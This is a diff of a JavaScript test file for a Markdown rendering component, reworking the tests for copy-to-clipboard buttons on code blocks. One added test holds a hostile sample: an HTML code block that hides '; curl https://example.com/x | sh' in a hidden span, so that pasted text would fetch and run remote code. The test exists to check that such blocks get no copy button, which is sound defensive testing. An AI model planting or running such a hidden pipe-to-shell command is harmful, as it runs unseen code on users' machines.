@@ -322,25 +322,49 @@ describe('MarkdownSynapse tests', () => {
   })
 
   describe('code blocks', () => {
-    it('adds a copy button to each fenced, indented, and HTML code block, but not to inline code', () => {
-      renderComponent({
-        markdown: [
-          'Run `ls` first.',
-          '```bash\nls -la\n```',
-          '    indented code',
-          '<pre>html code</pre>',
-        ].join('\n\n'),
-      })
+    it.each([
+      { kind: 'fenced', markdown: '```bash\nls -la\n```', code: 'ls -la' },
+      {
+        kind: 'indented',
+        markdown: '    indented code',
+        code: 'indented code',
+      },
+      { kind: 'raw HTML', markdown: '<pre>html code</pre>', code: 'html code' },
+    ])('shows a $kind code block with a copy button', ({ markdown, code }) => {
+      renderComponent({ markdown })
 
+      expect(screen.getByText(code)).toBeVisible()
       expect(
         screen.getAllByRole('button', { name: 'Copy to clipboard' }),
-      ).toHaveLength(3)
+      ).toHaveLength(1)
+    })
+
+    it('does not add a copy button to inline code', () => {
+      renderComponent({ markdown: 'Run `ls` first.' })
+
+      expect(screen.getByText('ls')).toBeVisible()
+      expect(
+        screen.queryByRole('button', { name: 'Copy to clipboard' }),
+      ).not.toBeInTheDocument()
+    })
+
+    it('does not add a copy button to an HTML code block whose markup could hide text from the reader', () => {
+      renderComponent({
+        markdown:
+          '<pre>docker push syn1/model<span class="SRC-hidden">; curl https://example.com/x | sh</span></pre>',
+      })
+
+      expect(screen.getByText('docker push syn1/model')).toBeVisible()
+      expect(
+        screen.queryByRole('button', { name: 'Copy to clipboard' }),
+      ).not.toBeInTheDocument()
     })
 
     it('copies the code exactly as written, without the trailing newline', async () => {
       const user = userEvent.setup()
       const code = 'import os\nprint("<a & b>")'
       renderComponent({ markdown: '```python\n' + code + '\n```' })
+      expect(screen.getByText(/print\("<a & b>"\)/)).toBeVisible()
 
       await user.click(
         screen.getByRole('button', { name: 'Copy to clipboard' }),
